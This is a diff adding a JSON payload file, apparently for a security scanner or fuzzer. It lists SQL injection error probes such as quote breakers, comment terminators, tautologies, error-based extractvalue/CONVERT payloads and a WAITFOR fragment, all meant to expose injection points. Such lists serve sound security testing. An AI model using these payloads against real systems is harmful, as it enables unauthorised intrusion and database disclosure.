@@ -1,0 +1,27 @@
+{
+  "name": "SQL injection error probes",
+  "category": "sqli",
+  "purpose": "Break the query syntax so a database error reveals an injection point.",
+  "values": [
+    "'",
+    "\"",
+    "`",
+    "')",
+    "';",
+    "'--",
+    "'#",
+    "' --",
+    "\\",
+    "%27",
+    "' OR '1'='1",
+    "\" OR \"1\"=\"1",
+    "') OR ('1'='1",
+    "1 OR 1=1",
+    "'||'",
+    "' AND 1=CONVERT(int,'x')--",
+    "' AND extractvalue(1,concat(0x7e,version()))--",
+    "1'\"",
+    "0x27",
+    "';WAITFOR"
+  ]
+}
